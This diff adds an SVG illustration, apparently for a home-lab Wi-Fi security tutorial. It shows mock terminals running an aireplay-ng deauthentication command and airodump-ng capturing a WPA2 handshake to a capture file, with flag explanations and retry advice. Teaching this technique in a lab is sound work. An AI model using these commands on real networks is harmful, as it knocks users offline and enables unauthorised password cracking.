@@ -1,0 +1,57 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 860 470" font-family="ui-monospace, 'Cascadia Code', 'Courier New', monospace" role="img" aria-label="Two mock terminals: terminal 1 sends deauth frames with aireplay-ng, terminal 2 runs airodump-ng and shows the WPA handshake being captured">
+  <defs>
+    <linearGradient id="barD" x1="0" y1="0" x2="0" y2="1">
+      <stop offset="0" stop-color="#2b3340"/>
+      <stop offset="1" stop-color="#1c232e"/>
+    </linearGradient>
+  </defs>
+
+  <!-- ===== Terminal 1: deauth ===== -->
+  <rect x="8" y="8" width="844" height="188" rx="12" fill="#0d1117" stroke="#30363d" stroke-width="1.5"/>
+  <rect x="8" y="8" width="844" height="30" rx="12" fill="url(#barD)"/>
+  <rect x="8" y="26" width="844" height="12" fill="#1c232e"/>
+  <circle cx="28" cy="23" r="5.5" fill="#ff5f56"/>
+  <circle cx="46" cy="23" r="5.5" fill="#ffbd2e"/>
+  <circle cx="64" cy="23" r="5.5" fill="#27c93f"/>
+  <text x="430" y="27" text-anchor="middle" fill="#f85149" font-size="12.5" font-weight="bold">Terminal 1 - knock the client off (aireplay-ng)</text>
+
+  <g font-size="12.5">
+    <text x="24" y="66"><tspan fill="#56d364">$ </tspan><tspan fill="#c9d1d9">sudo aireplay-ng -0 3 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon</tspan></text>
+    <text x="24" y="92" fill="#8b949e">19:32:01  Waiting for beacon frame (BSSID: AA:BB:CC:DD:EE:FF) on channel 6</text>
+    <text x="24" y="116" fill="#c9d1d9">19:32:01  Sending 64 directed DeAuth to 11:22:33:44:55:66   [ 32|61 ACKs ]</text>
+    <text x="24" y="140" fill="#c9d1d9">19:32:02  Sending 64 directed DeAuth to 11:22:33:44:55:66   [ 27|58 ACKs ]</text>
+    <text x="24" y="164" fill="#8b949e">( -0 = deauth,  3 = a few bursts,  -a = the router,  -c = the client )</text>
+  </g>
+
+  <!-- arrow -->
+  <text x="430" y="216" text-anchor="middle" fill="#8b949e" font-size="20">&#8595;</text>
+  <text x="446" y="214" fill="#8b949e" font-size="12">the kicked device reconnects on its own</text>
+
+  <!-- ===== Terminal 2: airodump recording ===== -->
+  <rect x="8" y="230" width="844" height="232" rx="12" fill="#0d1117" stroke="#30363d" stroke-width="1.5"/>
+  <rect x="8" y="230" width="844" height="30" rx="12" fill="url(#barD)"/>
+  <rect x="8" y="248" width="844" height="12" fill="#1c232e"/>
+  <circle cx="28" cy="245" r="5.5" fill="#ff5f56"/>
+  <circle cx="46" cy="245" r="5.5" fill="#ffbd2e"/>
+  <circle cx="64" cy="245" r="5.5" fill="#27c93f"/>
+  <text x="430" y="249" text-anchor="middle" fill="#56d364" font-size="12.5" font-weight="bold">Terminal 2 - recording the air (airodump-ng)</text>
+
+  <!-- status line with the handshake -->
+  <text x="24" y="288" font-size="13"><tspan fill="#8b949e">CH 6 ][ Elapsed: 48 s ][ </tspan><tspan fill="#56d364" font-weight="bold">WPA handshake: AA:BB:CC:DD:EE:FF</tspan></text>
+  <text x="520" y="288" font-size="13" fill="#f0f6fc" font-weight="bold">&#8592; caught it!</text>
+
+  <!-- table -->
+  <rect x="20" y="300" width="820" height="22" fill="#161b22"/>
+  <g font-size="12.5" fill="#58a6ff">
+    <text y="316"><tspan x="28">BSSID</tspan><tspan x="178">PWR</tspan><tspan x="228">Beacons</tspan><tspan x="312">#Data</tspan><tspan x="378">CH</tspan><tspan x="418">ENC</tspan><tspan x="474">ESSID</tspan></text>
+  </g>
+  <g font-size="12.5" fill="#c9d1d9">
+    <text y="340"><tspan x="28">AA:BB:CC:DD:EE:FF</tspan><tspan x="178" fill="#56d364">-38</tspan><tspan x="228">412</tspan><tspan x="312">1,059</tspan><tspan x="378">6</tspan><tspan x="418">WPA2</tspan><tspan x="474" fill="#f0f6fc" font-weight="bold">HOME-LAB</tspan></text>
+  </g>
+
+  <line x1="20" y1="360" x2="840" y2="360" stroke="#21262d"/>
+  <text x="28" y="386" font-size="12.5" fill="#8b949e">What you recorded is the <tspan fill="#f0f6fc">handshake</tspan>, a locked form of the password, written to disk:</text>
+  <text x="28" y="408" font-size="12.5" fill="#9cd2ff">lab-capture-01.cap</text>
+  <text x="28" y="438" font-size="12.5" fill="#8b949e">No handshake line yet? The client has not reconnected. Send another small deauth burst</text>
+  <text x="28" y="456" font-size="12.5" fill="#8b949e">and keep this window running.</text>
+</svg>
